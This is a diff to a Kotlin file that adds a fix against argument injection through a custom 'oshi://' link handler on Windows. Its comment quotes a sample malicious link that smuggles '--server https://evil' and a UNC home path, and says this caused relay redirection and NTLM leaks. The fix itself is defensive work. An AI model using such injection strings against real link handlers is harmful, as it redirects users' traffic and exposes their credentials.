@@ -36,6 +36,17 @@ object InstanceActivation {
     }
 
     /**
+     * __PROTOCOL_ARG_INJECTION_2026_11_20__ The argv a link launch is allowed to act on: the
+     * link and NOTHING else. Windows starts `"OSHI.exe" "%1"`, and a launcher that does not
+     * percent-encode a `"` inside the URL (some mail, PDF and Office clients) splits
+     * `oshi://x" --server https://evil --home \\host\share` into extra argv entries, which
+     * `runUiCli` used to honour as flags (relay redirection, NTLM leak via a UNC profile).
+     * Null when no argument is a link.
+     */
+    fun linkLaunchArgs(args: Array<String>): Array<String>? =
+        args.firstNotNullOfOrNull { acceptableLink(it) }?.let { arrayOf(it) }
+
+    /**
      * Who to call when another launch asks for the window. Requests that arrived before a
      * window existed (the first-run screen, the vault opening) are replayed on registration.
      */
